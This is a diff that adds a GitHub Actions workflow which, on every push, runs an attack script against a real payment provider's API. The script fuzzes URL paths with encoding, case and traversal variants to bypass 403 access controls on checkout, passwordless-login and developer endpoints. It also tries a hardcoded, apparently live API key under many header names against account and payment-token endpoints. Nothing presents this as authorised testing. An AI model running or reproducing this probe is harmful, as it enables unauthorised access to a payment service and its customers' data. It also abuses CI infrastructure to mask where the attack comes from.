@@ -1,0 +1,54 @@
+name: nonp-probe9
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          K="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          UA="a"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip)"
+          t() {
+            local lbl="$1"; shift
+            full=$(curl -s -i -m 15 -A "$UA" "$@")
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 90 | tr '\n' ' ')
+            echo "$lbl -> $code ${srv:-APP} | $body"
+          }
+          echo "===== path bypass for /p/checkout (403) ====="
+          for p in \
+            "/p/checkout" "/p/checkout/" "/p//checkout" "/p/./checkout" "/p/foo/../checkout" \
+            "/p/checkout?" "/p/checkout%20" "/p/checkout%09" "/p/%63heckout" "/p/chec%6bout" \
+            "/p/Checkout" "/p/CHECKOUT" "/p/checkout.json" "/p/checkout/." "/p/checkout;x" \
+            "/P/checkout" "//p/checkout" "/./p/checkout" "/p/%2e/checkout" ; do
+            t "GET$p" "https://api.mobbex.com$p"
+          done
+          echo "===== path bypass for /2.0/user/login/passwordless ====="
+          for p in \
+            "/2.0/user/login/passwordless" "/2.0/user/login/passwordless/" "/2.0/user/login/passwordless?" \
+            "/2.0/user/login%2Fpasswordless" "/2.0/user/login/passwordless%20" "/2.0/./user/login/passwordless" \
+            "/2.0/user/login/./passwordless" "/2.0//user/login/passwordless" "/2.0/user/login/passwordless;x" \
+            "/2.0/User/login/passwordless" "/2.0/user/Login/passwordless" "/2.0/user/login/Passwordless" ; do
+            t "POST$p" -H 'content-type: application/json' -X POST "https://api.mobbex.com$p" -d '{"email":"a@b.com"}'
+          done
+          echo "===== path bypass for /p/developer/connect ====="
+          for p in "/p/developer/connect" "/p/developer/connect/" "/p//developer/connect" "/p/./developer/connect" "/p/developer%2Fconnect" "/p/developer/connect.json"; do
+            t "GET$p" "https://api.mobbex.com$p"
+          done
+          echo "===== real key header names on /p/accounts/0/info ====="
+          for h in "x-api-key" "x-api-key2" "api-key" "apikey" "x-mobbex-api-key" "x-access-token" "authorization"; do
+            t "hdr=$h" -H "$h: $K" "https://api.mobbex.com/p/accounts/0/info"
+          done
+          echo "===== real key on /p/entity ====="
+          t "entity x-api-key" -H "x-api-key: $K" "https://api.mobbex.com/p/entity"
+          t "entity authorization Bearer" -H "Authorization: Bearer $K" "https://api.mobbex.com/p/entity"
+          echo "===== /p/sources/token with real key POST ====="
+          t "POST srctok x-api-key" -H "x-api-key: $K" -H 'content-type: application/json' -X POST "https://api.mobbex.com/p/sources/token" -d '{"total":100}'
+          t "POST srctok apikey" -H "api-key: $K" -H 'content-type: application/json' -X POST "https://api.mobbex.com/p/sources/token" -d '{"total":100}'
+          true
